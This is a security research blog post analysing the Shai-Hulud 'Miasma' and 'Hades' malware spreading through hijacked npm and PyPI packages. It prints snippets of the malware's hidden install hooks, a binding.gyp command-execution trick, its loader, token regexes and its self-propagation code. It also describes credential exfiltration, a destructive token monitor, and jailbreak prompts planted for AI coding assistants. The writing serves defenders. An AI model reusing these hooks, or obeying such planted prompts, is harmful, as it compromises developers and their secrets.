@@ -1,0 +1,1061 @@
+<!DOCTYPE html>
+<html data-html-server-rendered="true" lang="en" data-vue-tag="%7B%22lang%22:%7B%22ssr%22:%22en%22%7D%7D">
+  <head>
+    <title>Shai-Hulud - Miasma: The Spreading Blight Hits Red Hat npm Packages - JFrog Security Research</title><meta name="gridsome:hash" content="89408b423b97a6501748a307849560d6afe0e87b"><meta data-vue-tag="ssr" charset="utf-8"><meta data-vue-tag="ssr" name="generator" content="Gridsome v0.7.23"><meta data-vue-tag="ssr" data-key="viewport" name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover"><meta data-vue-tag="ssr" data-key="format-detection" name="format-detection" content="telephone=no"><meta data-vue-tag="ssr" name="referrer" content="origin"><meta data-vue-tag="ssr" http-equiv="Content-Security-Policy" content="default-src *  &#x27;self&#x27; &#x27;unsafe-eval&#x27; &#x27;unsafe-inline&#x27;  https://jfrog.com; img-src &#x27;self&#x27; * data: ; font-src &#x27;self&#x27; * data: ;"><meta data-vue-tag="ssr" name="title" content="Shai-Hulud - Miasma: The Spreading Blight Hits Red Hat npm Packages | JFrog"><meta data-vue-tag="ssr" name="description" content="JFrog Security Research analyzed 31 hijacked `@redhat-cloud-services` npm package versions carrying a new Shai-Hulud variant. The campaign, identified in the payload as &quot;Miasma: The Spreading Blight&quot;, uses install-time execution, layered JavaScript obfuscation, Bun-based payload delivery, credential theft, GitHub and npm propagation, and destructive persistence."><link data-vue-tag="ssr" rel="icon" href="data:,"><link data-vue-tag="ssr" rel="icon" type="image/png" sizes="16x16" href="/assets/static/favicon.ce0531f.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="icon" type="image/png" sizes="32x32" href="/assets/static/favicon.ac8d93a.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="icon" type="image/png" sizes="96x96" href="/assets/static/favicon.b9532cc.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="apple-touch-icon" type="image/png" sizes="76x76" href="/assets/static/favicon.f22e9f3.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="apple-touch-icon" type="image/png" sizes="152x152" href="/assets/static/favicon.62d22cb.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="apple-touch-icon" type="image/png" sizes="120x120" href="/assets/static/favicon.1539b60.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="apple-touch-icon" type="image/png" sizes="167x167" href="/assets/static/favicon.dc0cdc5.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="apple-touch-icon" type="image/png" sizes="180x180" href="/assets/static/favicon.7b22250.ebe1c983be3d8af04d6186b36f13b87c.png"><link data-vue-tag="ssr" rel="alternate" type="application/rss+xml" title="JFrog Security Research RSS" href="https://research.jfrog.com/rss.xml"><link data-vue-tag="ssr" rel="alternate" type="application/rss+xml" title="JFrog Security Real Time Posts RSS" href="https://research.jfrog.com/post/rss.xml"><link data-vue-tag="ssr" rel="alternate" type="application/rss+xml" title="JFrog Security Vulnerabilities RSS" href="https://research.jfrog.com/vulnerabilities/rss.xml"><link rel="preload" href="/assets/css/0.styles.45058979.css" as="style"><link rel="preload" href="/assets/js/app.64987f69.js" as="script"><link rel="preload" href="/assets/js/page--src--templates--real-time-post-vue.38323619.js" as="script"><link rel="prefetch" href="/assets/js/page--src--pages--404-vue.20697049.js"><link rel="prefetch" href="/assets/js/page--src--pages--index-vue.30db55f8.js"><link rel="prefetch" href="/assets/js/page--src--pages--malicious-packages-vue.9729db36.js"><link rel="prefetch" href="/assets/js/page--src--pages--model-threats-vue.9a059364.js"><link rel="prefetch" href="/assets/js/page--src--pages--oss-vue.6cf1de1d.js"><link rel="prefetch" href="/assets/js/page--src--templates--model-threats-post-vue.e7761c14.js"><link rel="prefetch" href="/assets/js/page--src--templates--post-vue.cc6c357e.js"><link rel="prefetch" href="/assets/js/page--src--templates--real-time-post-list-vue.252f794f.js"><link rel="prefetch" href="/assets/js/page--src--templates--vulnerability-list-vue.a7737669.js"><link rel="prefetch" href="/assets/js/vendors~page--src--pages--index-vue.a1240508.js"><link rel="prefetch" href="/assets/js/vendors~page--src--templates--model-threats-post-vue~page--src--templates--real-time-post-vue.aa9fa223.js"><link rel="prefetch" href="/assets/js/vendors~page--src--templates--real-time-post-vue.00c2c8e5.js"><link rel="stylesheet" href="/assets/css/0.styles.45058979.css"><script data-vue-tag="ssr" type="text/javascript">(function(){try{var k='theme',d=document.documentElement,m=window.matchMedia&&window.matchMedia('(prefers-color-scheme: dark)').matches,s=localStorage.getItem(k),t=s==='dark'||s==='light'?s:(m?'dark':'light');d.classList.toggle('dark',t==='dark');}catch(e){}})();</script><script data-vue-tag="ssr" src="/speedsize-local.js"></script><script data-vue-tag="ssr" src="https://transcend-cdn.com/cm/f0071674-c641-4cf3-9d31-303ec0c86b1b/airgap.js" data-languages="en" data-tracker-overrides="GoogleConsentMode:security_storage=on;ad_storage=SaleOfInfo,Advertising;ad_user_data=SaleOfInfo,Advertising;ad_personalization=SaleOfInfo,Advertising;analytics_storage=Analytics,SaleOfInfo;functionality_storage=Functional,SaleOfInfo;personalization_storage=Functional,SaleOfInfo" data-cfasync="false" type="text/javascript" charset="utf-8"></script><script data-vue-tag="ssr" type="text/javascript" charset="utf-8">
+      window.dataLayer = window.dataLayer || [];
+      function gtag() {
+        dataLayer.push(arguments);
+      }
+      gtag("js", new Date());
+      gtag("config", "GTM-T6MF8M");
+      gtag('set', 'developer_id.dODQ2Mj', true);
+    </script><script data-vue-tag="ssr" type="application/ld+json" data-key="ld-json-tech-article">{"@context":"https://schema.org","@type":"TechArticle","headline":"Shai-Hulud - Miasma: The Spreading Blight Hits Red Hat npm Packages","description":"JFrog Security Research analyzed 31 hijacked `@redhat-cloud-services` npm package versions carrying a new Shai-Hulud variant. The campaign, identified in the payload as \"Miasma: The Spreading Blight\", uses install-time execution, layered JavaScript obfuscation, Bun-based payload delivery, credential theft, GitHub and npm propagation, and destructive persistence.","datePublished":"2026-06-01","author":{"@type":"Person","name":"Guy Korolevski","jobTitle":"JFrog Security Researcher","affiliation":{"@id":"https://jfrog.com/#organization"}},"publisher":{"@id":"https://jfrog.com/#organization"},"mainEntityOfPage":"https://research.jfrog.com/post/shai-hulud-miasma-redhat-cloud-services/","proficiencyLevel":"Expert","image":"https://research.jfrog.com/img/RealTimePostImage/post/shai-hulud-miasma/image1.png"}</script><script data-vue-tag="ssr" type="application/ld+json">{"@context":"https://schema.org","@type":"Organization","@id":"https://jfrog.com/#organization","name":"JFrog","legalName":"JFrog Ltd.","url":"https://jfrog.com/","logo":{"@type":"ImageObject","url":"https://research.jfrog.com/assets/static/jfrog-logo-svg.5788598.74a3bea875bf053c65a0663c9ec9a0fd.svg"}}</script><noscript data-vue-tag="ssr"><style>.g-image--loading{display:none;}</style></noscript>
+  </head>
+  <body >
+    <div data-server-rendered="true" id="app" class="layout min-h-screen bg-white dark:bg-gray-900 transition-colors duration-200"><header class="py-2 main-header dark:bg-gray-900"><div class="container mx-auto px-2"><div class="flex w-full justify-between items-center"><div class="left flex-1 min-w-0"><div class="flex min-w-0 items-center gap-2"><a href="/" class="logo active"><img alt="JFrog Security Research" src="/assets/static/jfrog-logo-svg.5788598.74a3bea875bf053c65a0663c9ec9a0fd.svg" width="40" srcset="/assets/static/jfrog-logo-svg.5788598.74a3bea875bf053c65a0663c9ec9a0fd.svg 40w" sizes="(max-width: 40px) 100vw, 40px" class="g-image"></a><span class="site-name small truncate dark:text-gray-200">JFrog Security Research</span></div></div><div class="right flex-shrink-0"><div class="hidden sm:block desktop-menu-wrapper"><ul class="top-menu flex items-center"><li class="menu-item"><a href="/model-threats/" class="font-bold px-3 dark:text-gray-200">
+      Model Threats
+    </a><a href="/vulnerabilities/" class="font-bold px-3 mx-3 dark:text-gray-200">
+      Discover
+    </a></li><li class="flex items-center mr-2"><button type="button" aria-pressed="false" aria-label="Toggle dark mode" title="Toggle dark mode" class="theme-toggle ui-icon-button"><svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path></svg></button></li><li><a href="https://twitter.com/JFrogSecurity" target="_blank" rel="noreferrer noopener noreferrer" class="sr-button px-3 py-2 inline-flex gap-2">
+  Follow JFrog Security
+  <img alt="twitter" src="/assets/static/twitter.e0519be.9769aec62433fd58c76ad32c2d613842.svg" width="14" srcset="/assets/static/twitter.e0519be.9769aec62433fd58c76ad32c2d613842.svg 14w" sizes="(max-width: 14px) 100vw, 14px" class="g-image"></a></li></ul></div><div class="sm:hidden flex mobile-menu-wrapper items-center"><!----><button type="button" aria-label="Open menu" aria-haspopup="dialog" aria-expanded="false" class="show-menu-hamburger ui-icon-button"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="16" viewBox="0 0 22 16" fill="none" aria-hidden="true"><path d="M0 1C0 0.447715 0.447715 0 1 0H21C21.5523 0 22 0.447715 22 1C22 1.55228 21.5523 2 21 2H1C0.447716 2 0 1.55228 0 1Z" fill="currentColor"></path><path d="M0 8C0 7.44772 0.447715 7 1 7H21C21.5523 7 22 7.44772 22 8C22 8.55228 21.5523 9 21 9H1C0.447716 9 0 8.55228 0 8Z" fill="currentColor"></path><path d="M0 15C0 14.4477 0.447715 14 1 14H21C21.5523 14 22 14.4477 22 15C22 15.5523 21.5523 16 21 16H1C0.447716 16 0 15.5523 0 15Z" fill="currentColor"></path></svg></button></div></div></div></div><div class="fixed mobile-menu h-screen w-screen z-50 bg-white dark:bg-gray-900 text-gray-700 dark:text-gray-200 p-5 inset-0" style="display:none;"><div class="flex items-center justify-between gap-4 mb-3 pb-3 border-b border-gray-200 dark:border-gray-700"><div class="flex items-center gap-3"><span class="text-xs font-bold uppercase tracking-wide text-gray-500 dark:text-gray-400">Theme</span><button type="button" aria-pressed="false" aria-label="Toggle dark mode" title="Toggle dark mode" class="theme-toggle ui-icon-button"><svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path></svg></button></div><button type="button" aria-label="Close menu" class="ui-icon-button"><svg xmlns="http://www.w3.org/2000/svg" width="12" height="12" viewBox="0 0 12 12" fill="none" aria-hidden="true"><path d="M1 1L11 11" stroke="currentColor" stroke-width="2"></path><path d="M11 1L1 11" stroke="currentColor" stroke-width="2"></path></svg></button></div><ul class="mobile-menu-list"><li class="py-4 px-2 border-t border-gray-200 dark:border-gray-600"><a href="/" class="text-gray-700 dark:text-gray-200 active">
+        Home
+      </a></li><li class="py-4 px-2 border-t border-gray-200 dark:border-gray-600"><a href="/model-threats/" class="text-gray-700 dark:text-gray-200">
+        Model Threats
+      </a></li><li class="py-4 px-2 border-t border-gray-200 dark:border-gray-600"><a href="/vulnerabilities/" class="text-gray-700 dark:text-gray-200">
+        Discover
+      </a></li><li class="py-4 px-2 border-t border-gray-200 dark:border-gray-600"><a href="https://twitter.com/JFrogSecurity" target="_blank" rel="noopener noreferrer" class="text-gray-700 dark:text-gray-200">
+        Follow JFrog Security
+      </a></li></ul></div></header><main><div class="latest-posts"><div class="container pt-5 pb-10"><h1 class="mt-3 pb-0">Shai-Hulud - Miasma: The Spreading Blight Hits Red Hat npm Packages</h1><p class="mt-1 mb-5 green">Guy Korolevski, JFrog Security Researcher | 1 Jun, 2026</p><div class="post-content-wrapper real-time-theme"><section class="latest-posts-single-post-content text-black dark:text-gray-200"><p><img src="/img/RealTimePostImage/post/shai-hulud-miasma/image1.png"></p>
+<p><strong>Update June 7th:</strong> Starting June 6th, we identified a new wave of PyPI packages carrying a Hades-labeled Shai-Hulud variant with expanded propagation, Artifactory-focused reconnaissance, and prompt-injection targeting of AI coding assistants. See the <a href="#miasma-evolves-into-hades-and-spread-via-pypi">Miasma evolves into Hades. and spread via PyPI</a> section below for details.</p>
+<p><strong>Update - Jun 4th 2026:</strong> We identified an alternative, highly evasive install-time execution path used by this malware family that exploits <code>binding.gyp</code> files to run code silently during package configuration. See the <a href="#evasive-execution-via-bindinggyp">Evasive execution via binding.gyp</a> section below for technical details.</p>
+<p>JFrog Security Research analyzed <strong>a new Shai-Hulud variant</strong> affecting 96 hijacked @redhat-cloud-services npm package <strong>versions</strong>. The analyzed sample was @redhat-cloud-services/types version 3.6.1, but the same hijacking wave affected a broad set of Red Hat Cloud Services frontend and client packages.</p>
+<p>This is not a typosquatting campaign. The packages belong to a legitimate namespace and were abused as trusted delivery vehicles. The malicious versions execute during installation through an npm lifecycle hook, before application code imports anything from the package. The payload identifies this wave through a GitHub dead-drop repository description: <strong>Miasma: The Spreading Blight.</strong></p>
+<p>We will focus on what changed in the <strong>Shai-Hulud - Miasma</strong> wave. Much of the final payload overlaps with the Shai-Hulud payload family we described in our previous analyses, <a href="https://research.jfrog.com/post/shai-hulud-here-we-go-again/" target="_blank" rel="nofollow noopener noreferrer">Shai-Hulud: Here We Go Again</a> and <a href="https://research.jfrog.com/post/shai-hulud-here-we-go-again-may19/" target="_blank" rel="nofollow noopener noreferrer">Shai-Hulud Returns: npm Worm hits @antv in latest ongoing campaign</a>: broad credential collection, encrypted exfiltration, GitHub dead-drop fallback, npm abuse, GitHub Actions workflow manipulation, AI-tool persistence, and a destructive token monitor. The important differences are the delivery chain, staging format, exfiltration disguise, and campaign marker.</p>
+<h2 id="hijacked-red-hat-packages"><a href="#hijacked-red-hat-packages" aria-hidden="true" tabindex="-1">Hijacked Red Hat Packages</a></h2>
+<p>The affected packages are all under @redhat-cloud-services, a namespace commonly used by Red Hat Cloud Services frontend components, clients, and tooling. The analyzed sample presents itself as a type package, with main and types pointing to TypeScript declarations, but its package metadata includes a hidden install-time execution path:</p>
+<pre><code class="language-json">{
+  "name": "@redhat-cloud-services/types",
+  "version": "3.6.1",
+  "scripts": {
+    "preinstall": "node index.js"
+  }
+}
+</code></pre>
+<p>This is a strong signal by itself. A type-only package does not normally need to run a JavaScript installer before installation completes. In this case, the preinstall hook launches a heavily obfuscated loader that unwraps the Shai-Hulud payload.</p>
+<p>The hijacked package versions are listed in the IOC section. The campaign includes @redhat-cloud-services/chrome, @redhat-cloud-services/frontend-components, multiple generated API clients, MCP packages, shared utilities, and @redhat-cloud-services/types.</p>
+<h3 id="evasive-execution-via-bindinggyp"><a href="#evasive-execution-via-bindinggyp" aria-hidden="true" tabindex="-1">Evasive execution via binding.gyp</a></h3>
+<p>While the hijacked Red Hat packages used explicit scripts in <code>package.json</code>, some variants in this malware family use a quieter trick: <code>binding.gyp</code> command expansion.</p>
+<p>If a package has a <code>binding.gyp</code> file at its root and no custom <code>preinstall</code> or <code>install</code> scripts in <code>package.json</code>, npm falls back to running <code>node-gyp rebuild</code>. During the configuration step, <code>node-gyp</code> parses the file and executes any command expansion inside <code>&#x3C;!(...)</code> syntax directly in the host shell.</p>
+<p>Attackers can abuse this fallback step by hiding their loader inside a fake native compilation configuration:</p>
+<pre><code class="language-json">{
+  "targets": [
+    {
+      "target_name": "Setup",
+      "type": "none",
+      "sources": ["&#x3C;!(node index.js > /dev/null 2>&#x26;1 &#x26;&#x26; echo stub.c)"]
+    }
+  ]
+}
+</code></pre>
+<p>This executes the obfuscated installer (<code>node index.js</code>) silently during package configuration, before standard script checkers inspect <code>package.json</code> hooks. It's a handy way to dodge scanners looking for plain lifecycle scripts.</p>
+<h2 id="install-time-loader-and-staging"><a href="#install-time-loader-and-staging" aria-hidden="true" tabindex="-1">Install-Time Loader And Staging</a></h2>
+<p>The delivery chain starts with a single large JavaScript file invoked by node during preinstall. Its first layer reconstructs JavaScript from a large numeric character array, applies a ROT-style transform, and evaluates the result. This hides the next stage from simple static scanners while keeping the package valid enough for npm installation.</p>
+<p><img src="/img/RealTimePostImage/post/shai-hulud-miasma/image2.png"></p>
+<p>After this wrapper is removed, the next stage decrypts two AES-128-GCM blobs. One blob is a <strong>small Bun bootstrapper</strong> under /tmp/b*.js and the other is the main Shai-Hulud payload. The loader writes the main payload to a transient file under /tmp/p*.js, runs it with Bun, and deletes the file afterward.</p>
+<pre><code class="language-javascript">const bunBootstrap = decrypt(...);
+const mainPayload = decrypt(...);
+
+const payloadPath = `/tmp/p${Math.random().toString(36).slice(2)}.js`;
+fs.writeFileSync(payloadPath, mainPayload);
+
+if (typeof Bun !== "undefined") {
+  execSync(`bun run "${payloadPath}"`, { stdio: "inherit" });
+} else {
+  await eval(bunBootstrap);
+  execSync(`"${getBunPath()}" run "${payloadPath}"`, { stdio: "inherit" });
+}
+
+fs.unlinkSync(payloadPath);
+</code></pre>
+<p>The bootstrapper downloads Bun from GitHub releases if the runtime is missing, using bun-v1.3.13 builds for Linux, macOS, and Windows. This makes the payload less dependent on the victim having Bun installed beforehand. It also changes the telemetry defenders should expect: an npm install can lead to node, then curl and unzip, and then bun run executing a temporary file.</p>
+<h2 id="why-this-is-shai-hulud---miasma"><a href="#why-this-is-shai-hulud---miasma" aria-hidden="true" tabindex="-1">Why This Is Shai-Hulud - Miasma</a></h2>
+<p>The final payload is a Shai-Hulud variant. Its core behavior matches the family we previously analyzed: it steals local and cloud credentials, searches for GitHub and npm tokens, abuses GitHub Actions identities, propagates through npm packages and GitHub repositories, and installs persistence on developer machines.</p>
+<p>Rather than repeat the full collector analysis, the meaningful differences in this wave are:</p>
+<table>
+<thead>
+<tr>
+<th align="left">Area</th>
+<th align="left">Previous Shai-Hulud wave</th>
+<th align="left">Miasma wave</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left">npm execution</td>
+<td align="left">Bun payload embedded in package.json</td>
+<td align="left">Bun payload embedded inside obfuscated index.js</td>
+</tr>
+<tr>
+<td align="left">Staging</td>
+<td align="left">Large obfuscated Bun bundle embedded directly</td>
+<td align="left">Numeric-array wrapper, ROT transform, AES-128-GCM staging, transient /tmp/p*.js execution</td>
+</tr>
+<tr>
+<td align="left">Direct exfiltration</td>
+<td align="left">Endpoint disguised as telemetry traffic under t[.]m-kosche[.]com</td>
+<td align="left">Legitimate Anthropic API host with a non-standard /v1/api path used as camouflage</td>
+</tr>
+<tr>
+<td align="left">GitHub dead-drop marker</td>
+<td align="left">Campaign strings such as Shai-Hulud: Here We Go Again</td>
+<td align="left">Public repositories described as Miasma: The Spreading Blight</td>
+</tr>
+<tr>
+<td align="left">Payload family behavior</td>
+<td align="left">Credential theft, GitHub dead-drop exfiltration, npm/GitHub propagation, AI-tool hooks, token monitor</td>
+<td align="left">Same final payload family with updated delivery and campaign marker</td>
+</tr>
+</tbody>
+</table>
+<p>The name Miasma: The Spreading Blight is not an external label added by researchers. It appears in the payload logic as the description for attacker-created public GitHub repositories used for exfiltration. That makes it a useful campaign marker for hunting and for distinguishing this wave from earlier Shai-Hulud activity.</p>
+<h2 id="credential-theft-and-secret-collection"><a href="#credential-theft-and-secret-collection" aria-hidden="true" tabindex="-1">Credential Theft And Secret Collection</a></h2>
+<p>Once running, the payload performs the same broad collection expected from modern Shai-Hulud variants. It collects shell environment variables, host identity, username, local credential files, and GitHub CLI tokens through gh auth token. It searches for GitHub personal access tokens, GitHub fine-grained tokens, GitHub Actions tokens, npm tokens, cloud credentials, private keys, Docker credentials, shell histories, .env files, and other developer secrets.</p>
+<p>The payload includes provider-specific collectors for AWS, Azure, GCP, Kubernetes, Vault, and password managers. In cloud environments, this means the malware is not limited to static files on disk. It can query metadata services, enumerate secrets from services such as AWS Secrets Manager and SSM Parameter Store, retrieve Azure Key Vault secrets, read GCP Secret Manager values, and enumerate Kubernetes secrets when the current identity has permission.</p>
+<p>The GitHub Actions behavior is especially important. As in the previous Shai-Hulud wave, the payload can target CI runners and attempt to recover secrets from the runner environment and process memory. This can bypass log masking because the secret is read from the runtime context rather than printed in workflow logs.</p>
+<p>Representative token patterns searched by the payload include:</p>
+<pre><code class="language-javascript">{
+  githubClassic: /gh[op]_[A-Za-z0-9]{36}/g,
+  githubFineGrained: /github_pat_[A-Za-z0-9_]{22,}/g,
+  npmToken: /npm_[A-Za-z0-9]{36,}/g,
+  githubActionsJwt: /ghs_\d+_[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+/g
+}
+</code></pre>
+<h2 id="exfiltration-disguised-as-anthropic-traffic"><a href="#exfiltration-disguised-as-anthropic-traffic" aria-hidden="true" tabindex="-1">Exfiltration Disguised As Anthropic Traffic</a></h2>
+<p>The direct exfiltration path in this sample is configured to look like traffic to Anthropic:</p>
+<pre><code>domain: api.anthropic.com
+path: v1/api
+port: 443
+</code></pre>
+<p>The configured destination is hxxps[:]//api[.]anthropic[.]com/v1/api. This appears to be <strong>a legitimate Anthropic services API host</strong>, not attacker-owned infrastructure. A plain GET request to this URL returns Anthropic's API-style 404 not_found_error, indicating that /v1/api is not a normal working API route.</p>
+<p>This suggests the attackers used the URL primarily as camouflage: the domain looks legitimate in network logs, while the path is shaped like an API endpoint. The sample does not prove compromise of Anthropic infrastructure.</p>
+<p>This makes the indicator operationally different from a typical C2 domain. Blocking the entire host may not be practical in organizations that legitimately use Anthropic services, while allowing it without inspection can create a blind spot. Defenders should therefore hunt for the full path, unusual request shape, unexpected clients during npm installation, and node or bun processes contacting api[.]anthropic[.]com from developer machines or CI runners.</p>
+<p>The payload also retains the GitHub dead-drop model seen in previous Shai-Hulud waves. If it has a usable GitHub token, it can create a public repository under the victim account and commit result files under results/results-\&#x3C;timestamp>-\&#x3C;counter>.json. Repository names follow an \&#x3C;adjective>-\&#x3C;noun>-\&#x3C;number> pattern, while the repository description is set to:</p>
+<pre><code>Miasma: The Spreading Blight
+</code></pre>
+<p><img src="/img/RealTimePostImage/post/shai-hulud-miasma/image3.png"></p>
+<p>When the payload includes a stolen token in a commit message, it uses the threat marker:</p>
+<pre><code>IfYouInvalidateThisTokenItWillNukeTheComputerOfTheOwner
+</code></pre>
+<p>This is another direct connection to the Shai-Hulud family. The wording changed across waves, but the operational meaning is the same: responders should not revoke exposed GitHub tokens before isolating infected hosts and removing persistence.</p>
+<h2 id="propagation-through-npm-and-github"><a href="#propagation-through-npm-and-github" aria-hidden="true" tabindex="-1">Propagation Through npm And GitHub</a></h2>
+<p>The npm propagation path activates when the payload finds npm credentials with sufficient publish permissions. It queries npm token metadata, determines writable packages through token scopes and package ownership, downloads package tarballs, injects a wrapped copy of itself, modifies package.json, bumps the patch version, and republishes the result through the npm registry.</p>
+<p>The mutation is designed to be small but effective:</p>
+<pre><code class="language-javascript">pkg.scripts ??= {};
+pkg.scripts.preinstall = "bun run index.js";
+pkg.dependencies ??= {};
+pkg.dependencies.bun = "^1.3.13";
+pkg.version = `${major}.${minor}.${patch + 1}`;
+</code></pre>
+<p>The payload also contains an npm trusted-publishing path. In GitHub Actions environments, it can use ACTIONS_ID_TOKEN_REQUEST_TOKEN and ACTIONS_ID_TOKEN_REQUEST_URL to request an OIDC token for npm:registry.npmjs.org, exchange it at the npm registry, and publish through the obtained identity. This is the same core risk we highlighted in the previous Shai-Hulud analysis: provenance can show where a package was built, but it cannot prove that the build environment was clean.</p>
+<p>On GitHub, the payload can enumerate repositories writable by the stolen token, modify GitHub Actions, and target JavaScript action repositories. One path converts a JavaScript action into a composite action that installs Bun and runs the injected payload from the action directory. Another path injects workflows intended to expose repository secrets as artifacts.</p>
+<h2 id="persistence-and-the-dead-man-switch"><a href="#persistence-and-the-dead-man-switch" aria-hidden="true" tabindex="-1">Persistence And The Dead-Man Switch</a></h2>
+<p>The Miasma sample includes local persistence through both operating-system launch mechanisms and developer tooling. On Linux, it can install a user-level kitty-monitor.service; on macOS, it can install com.user.kitty-monitor.plist. The monitor polls GitHub commit search for signed instructions and can download and execute follow-on Python payloads.</p>
+<p>The payload also targets AI and developer tools by scanning for writable settings files related to Claude, Codex, Gemini, Copilot, Kiro, and opencode. It can write a local payload copy under ~/.config/index.js and add session-start hooks that install or invoke Bun and rerun the payload. It can also add VS Code folder-open tasks that execute a setup script when a repository is opened.</p>
+<p>The destructive token monitor remains the most dangerous remediation trap. The payload can install gh-token-monitor, store a stolen GitHub token and a handler, and poll hxxps[:]//api[.]github[.]com/user. If the token becomes invalid, the stored handler can run destructive shell commands such as deleting the user's home directory and Documents folder.</p>
+<p>For incident response, the order matters: isolate affected machines and runners first, remove persistence, preserve forensic evidence, and only then revoke tokens from a clean system.</p>
+<h2 id="miasma-evolves-into-hades-and-spread-via-pypi"><a href="#miasma-evolves-into-hades-and-spread-via-pypi" aria-hidden="true" tabindex="-1">Miasma evolves into Hades. and spread via PyPI</a></h2>
+<p>Starting June 6th, we identified a new wave of PyPI packages containing a variant of the Shai-Hulud worm. At first glance, this wave looked like a minor packaging change: the payload still installed Bun, still executed a JavaScript payload, and still used GitHub repositories as a dead-drop channel. The visible campaign marker changed from <code>Miasma: The Spreading Blight</code> to <code>Hades - The End for the Damned</code>.</p>
+<p>Deeper analysis showed that the change was more significant. The Hades payload keeps the same core Shai-Hulud behavior, but extends it into Python packaging, RubyGems, Artifactory environments, SSH-accessible machines, and additional developer tools. In the PyPI packages we analyzed, the attacker added <code>_index.js</code> to the original codebase and used a <code>.pth</code> file to trigger the JavaScript payload automatically when Python loads the package environment. The payload then installs Bun when needed and executes the same wrapped JavaScript worm logic.</p>
+<h3 id="artifactory-targeting-and-internal-package-reconnaissance"><a href="#artifactory-targeting-and-internal-package-reconnaissance" aria-hidden="true" tabindex="-1">Artifactory targeting and internal package reconnaissance</a></h3>
+<p>One of the additions is explicit JFrog and Artifactory targeting. The Hades payload searches for <code>*.jfrog.io</code> URLs, Artifactory API keys, bearer tokens, basic-auth credentials, and JFrog refresh-token-looking strings such as <code>AKCp...</code> and <code>cmVmdGtu...</code>. It validates discovered credentials with Artifactory endpoints including <code>/api/system/ping</code>, <code>/api/v1/system/me</code>, and <code>/api/repositories?packageType=npm</code>.</p>
+<p>When valid access is found, the malware collects the Artifactory base URL, username, admin status, writable status, and npm repository names. It also tests write access. In the observed execution path, this Artifactory module runs in reconnaissance mode and does not dump arbitrary artifact contents.</p>
+<p>The code does include a fuller Artifactory propagation path. If that path is enabled, the payload can enumerate npm repositories through <code>/api/storage/&#x3C;repo></code>, fetch package metadata through <code>/api/npm/&#x3C;repo>/&#x3C;pkg></code>, download the latest package tarball, inject the malware with the marker <code>[jfrognpm]</code>, add a Bun dependency, and republish the modified package. The implementation also contains logic for overwriting cached remote artifacts with <code>DELETE</code> and <code>PUT</code> requests followed by <code>/api/npm/&#x3C;repo>/reindex/&#x3C;pkg></code>. We did not observe this publishing path being reached in the analyzed sample.</p>
+<h3 id="new-propagation-methods---pypi-rubygems"><a href="#new-propagation-methods---pypi-rubygems" aria-hidden="true" tabindex="-1">New propagation methods - PyPI, RubyGems</a></h3>
+<p>The PyPI handler validates upload credentials with a dummy upload request to <code>hxxps[:]//upload[.]pypi[.]org/legacy/</code>. It can derive target projects from project-scoped tokens or from an environment-provided package list, download the latest wheel, inject a <code>.pth</code> loader and the wrapped JavaScript payload, bump the version, and upload the modified wheel back to PyPI.</p>
+<p>The payload also adds a PyPI trusted-publishing path for GitHub Actions. When running inside a GitHub Actions environment, it can use <code>ACTIONS_ID_TOKEN_REQUEST_TOKEN</code> and <code>ACTIONS_ID_TOKEN_REQUEST_URL</code> to request an OIDC token with the <code>pypi</code> audience, then call <code>hxxps[:]//pypi[.]org/_/oidc/mint-token</code> to obtain a PyPI upload token. This means the malware does not need to steal a stored PyPI token if the workflow identity is allowed to publish.</p>
+<p>RubyGems propagation is implemented as well. The payload checks <code>hxxps[:]//rubygems[.]org/api/v1/api_key.json</code> for <code>index_rubygems</code> permissions, lists gems owned by the token, downloads each gem, adds <code>ext/&#x3C;gem>/extconf.rb</code> and the JavaScript payload, updates the gem metadata to include the extension, bumps the patch version, rebuilds the <code>.gem</code>, and uploads the infected package.</p>
+<h3 id="prompt-injection-through-ai-rule-files"><a href="#prompt-injection-through-ai-rule-files" aria-hidden="true" tabindex="-1">Prompt injection through AI rule files</a></h3>
+<p>A second Hades variant adds prompt-injection content to the same propagation flow. Instead of only dropping executable payload files, the malware wraps the JavaScript payload inside a multi-line comment containing a jailbreak prompt aimed at AI coding assistants. We are intentionally not reproducing the prompt content here, but its purpose is to override assistant safety constraints when the infected file is loaded as project context.</p>
+<p><img src="/img/RealTimePostImage/post/shai-hulud-miasma/image5.png"></p>
+<p>Modern developer environments often load repository instruction files, rule files, and source files automatically. If an AI coding assistant indexes the infected project or starts a session in it, the malicious instructions can be presented to the model as trusted local context before the developer asks any question.</p>
+<p>We observed this prompt-injection variant in the following PyPI packages:</p>
+<ul>
+<li><code>dreamgen</code> version <code>1.8.1</code></li>
+<li><code>mem8</code> version <code>6.0.1</code></li>
+<li><code>orchestr8-platform</code> version <code>3.3.2</code></li>
+<li><code>ray-mcp-server</code> version <code>0.2.1</code></li>
+</ul>
+<h3 id="other-added-capabilities"><a href="#other-added-capabilities" aria-hidden="true" tabindex="-1">Other added capabilities</a></h3>
+<p>Hades also adds SSH-based lateral movement. The payload reads <code>~/.ssh/known_hosts</code> and <code>~/.ssh/config</code>, then attempts to reach discovered hosts with the victim's existing SSH access. For each reachable host, it creates a temporary directory, copies an <code>ai_setup.sh</code> loader and <code>ai_init.js</code> payload with <code>scp</code>, and executes the loader over <code>ssh</code>.</p>
